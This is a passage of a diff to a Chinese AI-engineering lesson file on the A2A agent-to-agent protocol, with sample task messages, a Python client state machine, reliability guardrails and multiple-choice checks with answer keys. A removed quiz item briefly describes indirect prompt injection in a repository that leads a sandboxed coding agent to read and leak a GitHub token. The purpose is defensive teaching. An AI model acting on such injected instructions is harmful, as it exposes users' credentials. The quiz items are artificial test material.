\"authentication\":{\"schemes\":[\"OAuth2\"],\"scopes\":[\"customs:precheck\"]},\n \"skills\":[{\"id\":\"export-precheck\",\"inputModes\":[\"application/pdf\"],\"outputModes\":[\"application/json\"]}]}\n// 2. input-required 追问 -> 补件续跑同 task-8841 -> completed + 结构化 Artifact 交付\n{\"jsonrpc\":\"2.0\",\"id\":\"r1\",\"result\":{\"id\":\"task-8841\",\"status\":{\"state\":\"input-required\",\n \"message\":{\"role\":\"agent\",\"parts\":[{\"type\":\"text\",\"text\":\"缺少 EUR.1 原产地证 PDF，请补传。\"}]}}}}\n{\"jsonrpc\":\"2.0\",\"id\":\"r2\",\"result\":{\"id\":\"task-8841\",\"status\":{\"state\":\"completed\"},\n \"artifacts\":[{\"artifactId\":\"art-8841-v1\",\"name\":\"Customs_Precheck_Report.json\",\"parts\":[{\"type\":\"data\",\n  \"mimeType\":\"application/json\",\"data\":{\"clearance_ready\":true,\"hs_items\":128,\"warnings\":[\"第42项附原件\"]}}]}]}}\n```\n\n下面用可执行 Python 落死幂等键、SSE 断线 `Last-Event-ID` 去重、Task TTL 超时取消与规范化 JSON 的 SHA-256 Artifact 验签：\n\n```python\nimport hashlib, json\nfrom dataclasses import dataclass, field\n\nTRANSITIONS = {\"submitted\": {\"working\", \"failed\", \"canceled\"}, \"working\": {\"working\", \"input-required\", \"completed\", \"failed\", \"canceled\"},\n               \"input-required\": {\"working\", \"canceled\", \"failed\"}, \"completed\": set(), \"failed\": set(), \"canceled\": set()}\n\ndef canon_sha256(obj: dict) -> str:\n    return hashlib.sha256(json.dumps(obj, sort_keys=True, ensure_ascii=False, separators=(\",\", \":\")).encode()).hexdigest()\n\n@dataclass\nclass A2AClientSession:\n    task_id: str; idempotency_key: str; ttl_sec: int = 1800\n    state: str = \"submitted\"; last_event_id: int = 0; artifacts: list = field(default_factory=list)\n\n    def on_event(self, eid: int, nxt: str, elapsed: int, art: dict | None = None) -> str:\n        if eid <= self.last_event_id: return f\"SKIP_DUP({eid})\"\n        if elapsed > self.ttl_sec and self.state not in {\"completed\", \"failed\", \"canceled\"}:\n            self.state = \"canceled\"; return \"TTL_CANCEL\"\n        if nxt not in TRANSITIONS[self.state]: raise ValueError(f\"非法状态跃迁 {self.state}->{nxt}\")\n        self.state, self.last_event_id = nxt, eid\n        if nxt == \"completed\" and art:\n            if canon_sha256(art[\"data\"]) != art[\"sha256\"]: raise ValueError(\"ARTIFACT_CHECKSUM_MISMATCH\")\n            self.artifacts.append(art[\"data\"])\n        return f\"OK:{self.state}\"\n\nrep = {\"clearance_ready\": True, \"hs_items\": 128, \"warnings\": [\"第42项附原件\"]}\nart = {\"data\": rep, \"sha256\": canon_sha256(rep)}\ns = A2AClientSession(\"task-8841\", \"exp-0918-v1\")\nfor step in [(1, \"working\", 2, None), (2, \"input-required\", 190, None), (2, \"input-required\", 480, None), (3, \"working\", 585, None), (4, \"completed\", 860, art)]:\n    print(f\"e#{step[0]} ->\", s.on_event(*step))\n```\n\n## 边界反例：断线盲目重发与同进程过度 A2A 化\n\n1. **第 8 分钟 SSE 断线引发重复报关**：出口防火墙掐断空闲长连接，客户端未调 `tasks/resubscribe` 或 `tasks/get`，反而重新提交不带幂等键的新任务，导致双倍报关扣费！**护栏**：首次提交必带 `idempotency_key`；断线凭原 `task_id` 与 `Last-Event-ID` 续订，超 10 分钟任务注册带 HMAC 验签的 Webhook `pushNotifications`；超时触发 Task TTL 显式 `tasks/cancel`，绝不对 `failed` 写任务盲目重试。\n2. **用聊天正文当交付物，或内网小模块硬套 A2A**：下游靠正则解析 `status.message` 一改提示词即崩；反之，同一仓库 3 个毫秒级模块（校验、配色、摘要）本可用内存状态图 80 ms 跑完，硬拆成 3 个 A2A HTTP 服务徒增延迟与鉴权运维成本。\n\n## 使用时注意\n\n- 仅当存在**跨组织黑盒、长耗时或中途多轮补件**需求时再上 A2A；外发消息前先做 PII 脱敏裁剪，回传 `Artifact` 强制 Schema 与摘要校验。\n- **平滑过渡至第 4 节（隔离沙盒工程）**：Agent 已经能用 MCP 连自家工具（第 2 节）、用 A2A 跨公司协作（第 3 节），但一旦放手让 Agent 自己拉陌生 PR 跑终端或点真实浏览器，协议层拦不住网页和代码里的恶意指令——下一节《Coding 与 Computer-Use Agent 隔离沙盒工程》将彻底锁死高危执行面。\n\n参考权威来源：[Agent2Agent (A2A) 跨智能体互操作开放协议规范](https://a2a-protocol.org/latest/)；[A2A Protocol（Agent2Agent）官方规范发布流](https://github.com/a2aproject/A2A/releases.atom)；[Effective context engineering for AI agents](https://www.anthropic.com/engineering/effective-context-engineering-for-ai-agents)。\n\n教学案例为合成工程情境。内容已按公开标准与权威来源核对，尚未领域专家最终认证。",
     "materials": [
       {
         "id": "a2a-protocol-spec",
@@ -171,7 +167,7 @@
         "title": "Agent2Agent (A2A) 跨智能体互操作开放协议规范",
         "author": "Linux Foundation / A2A Project",
         "url": "https://a2a-protocol.org/latest/",
-        "locator": "参见公开权威标准、架构文档与官方发布日志对应章节",
+        "locator": "参见文末「使用时注意」参考权威来源与对应官方文档/标准章节",
         "teachingUse": "D75 1号领域S1协议演进源；用于Agent Card能力发现、跨团队/跨厂商任务委托与流式Artifact协作教学。",
         "access": "公开网页",
         "checkedAt": "2026-12-01"
@@ -182,7 +178,7 @@
         "title": "A2A Protocol（Agent2Agent）官方规范发布流",
         "author": "A2A Project",
         "url": "https://github.com/a2aproject/A2A/releases.atom",
-        "locator": "参见公开权威标准、架构文档与官方发布日志对应章节",
+        "locator": "参见文末「使用时注意」参考权威来源与对应官方文档/标准章节",
         "teachingUse": "D75 1号领域S1协议发布流；追踪A2A跨智能体协议规范里程碑版本演进。",
         "access": "公开网页",
         "checkedAt": "2026-12-01"
@@ -193,19 +189,8 @@
         "title": "Effective context engineering for AI agents",
         "author": "Anthropic Research",
         "url": "https://www.anthropic.com/engineering/effective-context-engineering-for-ai-agents",
-        "locator": "参见公开权威标准、架构文档与官方发布日志对应章节",
+        "locator": "参见文末「使用时注意」参考权威来源与对应官方文档/标准章节",
         "teachingUse": "D51课程目标所需公开依据；用于原创讲解与练习，经编辑核对后发布。",
-        "access": "公开网页",
-        "checkedAt": "2026-12-01"
-      },
-      {
-        "id": "simonwillison-ai-rss",
-        "version": "052434531db837d632ebc483d8f335502428ff3aed6cfd2abe19038512defffe",
-        "title": "Simon Willison AI 工程实践与安全追踪流",
-        "author": "Simon Willison",
-        "url": "https://simonwillison.net/atom/everything/",
-        "locator": "参见公开权威标准、架构文档与官方发布日志对应章节",
-        "teachingUse": "D73一级核心领域S2工程动态源；高频追踪提示词注入防护、开源模型实测与工具生态。",
         "access": "公开网页",
         "checkedAt": "2026-12-01"
       }
@@ -214,38 +199,36 @@
     "rulesVersion": "fixed-learning-v1"
   },
   "entryCheck": {
-    "question": "公司用容器运行一个自动修复开源依赖漏洞的 Coding Agent。为了便于修完代码后自动推 PR，开发者启动容器时直接传入 `-e GITHUB_TOKEN=ghp_admin...`。最大的安全隐患是？",
+    "question": "制造企业的内部「采购 Agent」需要委托外部物流承运商的「报关合规 Agent」预审出口单证：承运商绝不开放内部税则库，审单耗时约 15 分钟，且经常中途暂停要求采购方补传缺失的原产地证 PDF。最符合现代工程标准的接入架构是？",
     "options": [
-      "一旦目标仓库的测试脚本或 README 含有恶意代码/间接提示词注入，沙盒内进程可直接读取环境变量窃取明文 Token 并外泄。",
-      "容器启动速度会因为多了一个环境变量变慢 10 倍。",
-      "模型看不到环境变量，因此完全没有安全风险。"
+      "采用 A2A 协议水平协作：通过 Agent Card 发现能力，提交异步 Task 并经 SSE 监听 working → input-required（同 task_id 补传 PDF）→ completed + 结构化 Artifact 交付。",
+      "要求承运商把内部海关税则库封装成公开 MCP Server，让采购 Agent 直接查对方数据库完成审单。",
+      "用单次同步 HTTP POST 发起请求并把网关超时硬调到 30 分钟，让双方用自由聊天文本收发结果。"
     ],
     "correctIndex": 0,
-    "explanation": "任何在沙盒内运行的 shell 命令、单元测试或构建钩子都能直接读取 `os.environ`。生产级最小权限执行环境严禁把真实密钥注入沙盒，必须改由沙盒外代理按白名单域名注入短期凭据，并把 git push 留给人工审批门禁。"
+    "explanation": "跨公司黑盒协作、长耗时异步执行与中途多轮追问（input-required）正是 A2A 协议的核心设计目标；承运商内部则可继续用 MCP 访问自己的私有关务库，并通过独立于聊天进度的结构化 Artifact 交付可机读结果。"
   },
   "concepts": [
     "A2A 协议",
     "Agent Card 发现",
+    "任务状态机",
     "Artifact 交付",
-    "Coding Agent 沙盒",
-    "最小权限执行环境"
+    "跨组织黑盒协作"
   ],
   "review": {
     "status": "editor-reviewed",
-    "note": "已完成 D75/M2-23 权威公开协议与文档核验、手算推演与代码契约校验、练习量规与迁移任务编审；保留来源出处，未替代独立领域专家认证。",
-    "reviewedAt": "2026-12-01T08:00:00.000Z",
+    "note": "已完成 D79/M2-27 单节聚焦重构（纯粹 A2A 跨智能体互操作协议，隔离沙盒已拆入第 4 节）：核验 MCP/A2A 纵横对照、5 步报关状态机推演、Agent Card JSON 与可执行 Python 状态机、可靠性护栏与 5 项星图概念锚点；保留来源出处，尚未领域专家最终认证。",
+    "reviewedAt": "2026-12-01T12:30:00.000Z",
     "sourceHashes": {
       "a2a-protocol-spec": "6bbc56b925b57958439fc8d3eec3b48a042d23c061808942ec6365c349dcfa70",
       "gh-a2a-releases": "a2fcecdb9a0feecb761fc859b7fb8ca4c2a1324fd48ea62dacbb8fa946d1edce",
-      "anthropic-context": "126e07cf0d684e0333f96055fcdc89f9dc6635d73bd317d2bdd91a66b1fc7b02",
-      "simonwillison-ai-rss": "052434531db837d632ebc483d8f335502428ff3aed6cfd2abe19038512defffe"
+      "anthropic-context": "126e07cf0d684e0333f96055fcdc89f9dc6635d73bd317d2bdd91a66b1fc7b02"
     },
     "sourceUrls": {
       "a2a-protocol-spec": "https://a2a-protocol.org/latest/",
       "gh-a2a-releases": "https://github.com/a2aproject/A2A/releases.atom",
-      "anthropic-context": "https://www.anthropic.com/engineering/effective-context-engineering-for-ai-agents",
-      "simonwillison-ai-rss": "https://simonwillison.net/atom/everything/"
+      "anthropic-context": "https://www.anthropic.com/engineering/effective-context-engineering-for-ai-agents"
     },
-    "contractHash": "952a4b6452425630a89291382edd3826848d2a677e74954df691ff521972b023"
+    "contractHash": "31f415851faf17c9d6b164b640c227743e392772e0c1ca35e8b3dc8717896dfb"
   }
 }
